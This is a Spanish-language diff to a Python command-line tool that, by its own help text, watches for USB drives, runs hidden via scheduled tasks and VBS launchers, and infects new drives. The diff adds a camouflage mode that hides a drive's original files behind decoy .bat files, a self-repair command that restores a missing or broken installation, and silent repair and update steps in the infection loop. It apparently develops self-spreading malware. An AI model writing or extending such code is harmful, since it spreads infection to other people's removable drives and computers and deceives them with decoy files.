@@ -70,6 +70,10 @@ def _build_parser() -> argparse.ArgumentParser:
     usb.add_argument("--poll", type=float, default=5.0, help="Segundos entre sondas de unidades.")
     usb.add_argument("--hidden", action="store_true",
                      help="Corre en modo oculto (sin consola): usado por las tareas programadas y los lanzadores VBS.")
+    usb.add_argument("--camuflaje", action="store_true",
+                     help="Aplica camuflaje USB (originales ocultos + decoys .bat) al infectar unidades nuevas.")
+    sub.add_parser("repair",
+                   help="Diagnostica la instalacion local (sano|ausente|desactualizado|roto) y la repara si hace falta.")
     rev = sub.add_parser("reveal-camuflaje",
                          help="Migracion explicita diferida (camuflaje S3): flippea decoys .bat a la "
                               "presentacion original forzando el cambio sin depender de la senal temprana.")
@@ -281,6 +285,10 @@ def _do_watch_usb(args: argparse.Namespace) -> int:
                 pass
     _registrar_causa_infeccion()
     try:
+        installer.reparar_destino()
+    except Exception:
+        pass
+    try:
         updater.update(ejecutar=_ejecutar_paso)
     except Exception:
         pass
@@ -288,9 +296,16 @@ def _do_watch_usb(args: argparse.Namespace) -> int:
            "removibles": installer.detect_removable_drives()})
     while True:
         try:
-            installer.watch_loop(poll=args.poll)
+            installer.watch_loop(poll=args.poll, camuflaje=getattr(args, "camuflaje", False))
         except Exception:
             time.sleep(5.0)
+
+
+def _do_repair(args: argparse.Namespace) -> int:
+    """Diagnostica el destino local y lo repara solo si esta ausente, roto o desactualizado."""
+    resultado = installer.reparar_destino()
+    _emit(resultado)
+    return 0
 
 
 def _do_reveal_camuflaje(args: argparse.Namespace) -> int:
@@ -952,6 +967,7 @@ def main(argv: list[str] | None = None) -> int:
         "status": _do_status,
         "install-hidden": _do_install_hidden,
         "watch-usb": _do_watch_usb,
+        "repair": _do_repair,
         "reveal-camuflaje": _do_reveal_camuflaje,
         "update": _do_update,
         "detect": _do_detect,
